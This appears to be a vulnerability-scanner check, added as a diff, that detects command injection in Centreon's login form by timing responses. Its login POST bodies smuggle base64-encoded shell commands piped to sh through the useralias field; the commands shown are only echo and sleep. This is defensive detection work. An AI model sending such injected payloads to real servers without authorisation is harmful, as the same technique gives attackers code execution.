@@ -1,0 +1,142 @@
+# Centreon login useralias command injection (no CVE)
+#
+# The login form of Centreon 2.5.3 and earlier passes the useralias field to a shell command, so $(...) in it is
+# executed on the server (the NVT runs `id > file` and reads the file back).
+#
+# Detection (QoD 75, intrusive: the login form runs `sleep` on the server; nothing is written), under the web root
+# and /centreon:
+#   1. index.php answers 200 and names the product (Centreon).
+#   2. A login whose useralias runs `echo 5` is the control and must answer quickly (< 1.5 s).
+#   3. The same login running `sleep 2` must take at least 1.9 s and `sleep 4` at least 3.9 s, and the difference
+#      between the two must be at least 1.5 s: the delay follows the injected command, not the network.
+#
+# Ported from OpenVAS/Greenbone NASL 2014/gb_centreon_rce_11_14.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.105125); the NVT's own `sleep` fallback is used instead of writing a file into the
+# web root.
+uid: 3e8c4b17-a5d2-4f09-9c61-b7d02e5f8a43
+name: "Centreon login useralias command injection"
+description: |
+  The login form of Centreon 2.5.3 and earlier passes the useralias field to a shell command without sanitising it,
+  so a $(...) expression typed in the user name runs on the server.
+
+  This check recognises Centreon from index.php under the web root and /centreon, then sends login requests whose
+  useralias runs `echo 5` (control), `sleep 2` and `sleep 4`. The finding is reported when the control answers quickly
+  and the delays grow with the injected sleep. Nothing is written on the server.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [centreon, command-injection, rce, intrusive, time-based]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=centreon"
+  # OpenVAS/Greenbone NASL 2014/gb_centreon_rce_11_14.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-idx
+    action: set_var
+    var_name: idx
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/centreon"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: "", duration_ms: 0}
+
+  - id: init-s2
+    action: set_var
+    var_name: s2
+    var_value: {status: 0, body: "", duration_ms: 0}
+
+  - id: init-s4
+    action: set_var
+    var_name: s4
+    var_value: {status: 0, body: "", duration_ms: 0}
+
+  - id: index
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: idx
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(idx.body) == "string" { idx.body } else { "" };
+      #{ ok: idx.status == 200 && stridx(tolower(b), "centreon") >= 0 }
+    store_as: gt
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "useralias=%24%28echo+ZWNobyA1%7Cbase64+-d%7Csh%29%5C&password=&submit=Connect+%3E%3E"
+    condition: "gt.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: sleep2
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "useralias=%24%28echo+c2xlZXAgMg%3D%3D%7Cbase64+-d%7Csh%29%5C&password=&submit=Connect+%3E%3E"
+    condition: "gt.ok && ctl.status > 0 && ctl.duration_ms < 1500"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: s2
+
+  - id: sleep4
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "useralias=%24%28echo+c2xlZXAgNA%3D%3D%7Cbase64+-d%7Csh%29%5C&password=&submit=Connect+%3E%3E"
+    condition: "gt.ok && ctl.status > 0 && ctl.duration_ms < 1500 && s2.duration_ms >= 1900"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: s4
+
+  - id: check
+    action: script
+    code: |
+      #{ ok: gt.ok && ctl.status > 0 && ctl.duration_ms < 1500
+            && s2.status > 0 && s2.duration_ms >= 1900 && s2.duration_ms < ctl.duration_ms + 4000
+            && s4.status > 0 && s4.duration_ms >= 3900 && s4.duration_ms < ctl.duration_ms + 7500
+            && s4.duration_ms - s2.duration_ms >= 1500 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Centreon login useralias command injection"
+        description: "Login requests whose useralias runs sleep 2 and sleep 4 were delayed by the injected time while a request running echo answered quickly, so the useralias field is executed by a shell."
+        remediation: "Upgrade Centreon to a release later than 2.5.3."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/index.php with $(sleep 2) and $(sleep 4) in useralias took {{s2.duration_ms}} ms and {{s4.duration_ms}} ms; the control took {{ctl.duration_ms}} ms"
+      stop: true
